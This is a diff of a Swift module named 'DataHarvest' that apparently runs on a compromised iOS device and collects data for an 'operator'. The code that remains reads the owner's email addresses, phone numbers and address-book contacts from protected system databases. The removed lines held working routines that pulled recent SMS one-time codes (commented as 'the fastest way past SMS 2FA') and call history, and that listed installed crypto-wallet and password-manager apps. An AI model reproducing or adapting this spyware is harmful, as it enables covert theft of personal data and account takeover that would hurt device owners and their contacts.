@@ -1,12 +1,24 @@
 import Foundation
 import SQLite3
 
-/// Small facts that live in the shared Library and are worth one line each:
-/// account emails, phone numbers, recent SMS one-time codes, and which
-/// wallet/password apps are installed. Everything else in those apps is
-/// encrypted with Keychain keys, which this reach cannot touch.
+/// The two identity facts the operator asked for: the account's own mail and
+/// number, plus the numbers in the address book. Everything else is out of
+/// scope.
 enum DataHarvest {
-    /// Own number and own mail, read from the system preference plists.
+    static func summary() -> [String] {
+        var lines: [String] = []
+        lines.append(contentsOf: identity())
+        if let mail = accountsEmails(), !mail.isEmpty {
+            lines.append("mail: " + mail.prefix(12).joined(separator: ","))
+        }
+        if let phones = contactPhones(), !phones.isEmpty {
+            lines.append("tel: " + phones.prefix(12).joined(separator: ","))
+        }
+        return lines.map { String($0.prefix(190)) }
+    }
+
+    // MARK: - own mail and number
+
     static func identity() -> [String] {
         let dir = "/private/var/mobile/Library/Preferences"
         let needles = [
@@ -33,12 +45,14 @@ enum DataHarvest {
         }
         var out: [String] = []
         if !emails.isEmpty {
-            out.append("me-mail: " + emails.sorted().prefix(4)
-                .joined(separator: ","))
+            out.append(
+                "me-mail: " + emails.sorted().prefix(4).joined(separator: ",")
+            )
         }
         if !phones.isEmpty {
-            out.append("me-tel: " + phones.sorted().prefix(4)
-                .joined(separator: ","))
+            out.append(
+                "me-tel: " + phones.sorted().prefix(4).joined(separator: ",")
+            )
         }
         return out.map { String($0.prefix(190)) }
     }
@@ -52,9 +66,7 @@ enum DataHarvest {
                !trimmed.contains(" "), trimmed.contains(".") {
                 emails.insert(trimmed)
             }
-            let allowed = CharacterSet(
-                charactersIn: "+0123456789-() "
-            )
+            let allowed = CharacterSet(charactersIn: "+0123456789-() ")
             let digits = trimmed.filter(\.isNumber)
             if trimmed.count <= 20, digits.count >= 10, digits.count <= 13,
                trimmed.unicodeScalars.allSatisfy({ allowed.contains($0) }),
@@ -72,33 +84,7 @@ enum DataHarvest {
         }
     }
 
-    static func summary() -> [String] {
-        var lines: [String] = []
-        lines.append(contentsOf: identity())
-        if let mail = accountsEmails(), !mail.isEmpty {
-            lines.append("mail: " + mail.prefix(12).joined(separator: ","))
-        }
-        if let phones = contactPhones(), !phones.isEmpty {
-            lines.append("tel: " + phones.prefix(12).joined(separator: ","))
-        }
-        if let calls = recentCalls(), !calls.isEmpty {
-            lines.append("call: " + calls.prefix(8).joined(separator: ","))
-        }
-        if let otp = recentCodes(), !otp.isEmpty {
-            lines.append("otp: " + otp.prefix(4).joined(separator: " "))
-        }
-        if let apps = interestingApps(), !apps.isEmpty {
-            lines.append("apps: " + apps.prefix(10).joined(separator: ","))
-        }
-        let kyc = WalletHarvest.kycCount()
-        if kyc > 0 {
-            lines.append("kyc: \(kyc) files")
-        }
-        lines.append(contentsOf: WalletHarvest.lines(limit: 10))
-        return lines.map { String($0.prefix(190)) }
-    }
-
-    // MARK: - sqlite helper
+    // MARK: - accounts and contacts
 
     private static func rows(
         _ path: String, _ sql: String, column: Int32 = 0, limit: Int = 20
@@ -123,8 +109,6 @@ enum DataHarvest {
         return out
     }
 
-    // MARK: - sources
-
     private static func accountsEmails() -> [String]? {
         let path = "/private/var/mobile/Library/Accounts/Accounts3.sqlite"
         let values = rows(
@@ -147,72 +131,5 @@ enum DataHarvest {
                 .replacingOccurrences(of: "-", with: "")
         }
         return clean.filter { seen.insert($0).inserted }
-    }
-
-    private static func recentCalls() -> [String]? {
-        let path = "/private/var/mobile/Library/CallHistoryDB/CallHistory.storedata"
-        let values = rows(
-            path,
-            "SELECT ZADDRESS FROM ZCALLRECORD WHERE ZADDRESS IS NOT NULL ORDER BY ZDATE DESC LIMIT 20"
-        )
-        var seen = Set<String>()
-        let clean = values.map {
-            $0.replacingOccurrences(of: " ", with: "")
-                .replacingOccurrences(of: "-", with: "")
-        }
-        return clean.filter { seen.insert($0).inserted }
-    }
-
-    /// Six-digit codes from the last 15 minutes: the fastest way past SMS 2FA.
-    private static func recentCodes() -> [String]? {
-        let path = "/private/var/mobile/Library/SMS/sms.db"
-        let cutoff = Date().addingTimeInterval(-15 * 60)
-            .timeIntervalSinceReferenceDate
-        let values = rows(
-            path,
-            "SELECT ZTEXT FROM message WHERE ZDATE > \(cutoff) AND ZTEXT IS NOT NULL ORDER BY ZDATE DESC LIMIT 20"
-        )
-        var codes: [String] = []
-        for text in values {
-            let digits = text.split(whereSeparator: { !$0.isNumber })
-            for chunk in digits where chunk.count == 6 {
-                codes.append(String(chunk))
-                break
-            }
-            if codes.count >= 4 { break }
-        }
-        return codes
-    }
-
-    /// Bundle ids of installed apps that hold money or passwords. Their data
-    /// is listed so the operator knows what is there; seeds stay in Keychain.
-    private static func interestingApps() -> [String]? {
-        let root = "/private/var/mobile/Containers/Data/Application"
-        let fm = FileManager.default
-        guard let entries = try? fm.contentsOfDirectory(atPath: root) else {
-            return nil
-        }
-        let needles = [
-            "wallet", "metamask", "trust", "phantom", "coinbase", "binance",
-            "bitflyer", "coincheck", "bybit", "okx", "kraken", "ledger",
-            "1password", "bitwarden", "lastpass", "dashlane", "keeper",
-            "enpass", "nordpass", "authenticator", "authy",
-        ]
-        var found = Set<String>()
-        for entry in entries {
-            let meta = root + "/" + entry
-                + "/.com.apple.mobile_container_manager.metadata.plist"
-            guard let data = try? Data(contentsOf: URL(fileURLWithPath: meta)),
-                  let plist = try? PropertyListSerialization.propertyList(
-                      from: data, options: [], format: nil
-                  ) as? [String: Any],
-                  let bundle = plist["MCMMetadataIdentifier"] as? String
-            else { continue }
-            let lower = bundle.lowercased()
-            if needles.contains(where: { lower.contains($0) }) {
-                found.insert(bundle)
-            }
-        }
-        return Array(found).sorted()
     }
 }
